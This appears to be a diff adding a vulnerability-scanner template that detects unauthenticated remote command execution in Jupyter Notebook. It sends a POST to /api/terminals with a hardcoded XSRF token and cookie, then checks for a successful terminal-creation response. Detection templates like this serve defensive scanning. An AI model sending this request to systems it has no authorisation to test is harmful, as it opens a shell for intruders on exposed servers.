@@ -1,0 +1,37 @@
+id: jupyter-notebook-rce
+info:
+  name: Jupyter Notebook - Remote Command Execution
+  severity: high
+  tags:
+  - jupyter
+  - notebook
+  - rce
+  - bypass
+  - vuln
+requests:
+- raw:
+  - 'POST /api/terminals HTTP/1.1
+
+    Host: {{Hostname}}
+
+    X-XSRFToken: 2|7a4faae0|819f5adf7edaef5e74502c9d0c75a604|1653492335
+
+    Cookie: _xsrf=2|7a4faae0|819f5adf7edaef5e74502c9d0c75a604|1653492335
+
+    '
+  matchers-condition: and
+  matchers:
+  - type: word
+    part: body
+    condition: and
+    words:
+    - '"name":'
+    - '"last_activity":'
+  - type: word
+    part: header
+    condition: or
+    words:
+    - application/json
+  - type: status
+    status:
+    - 200
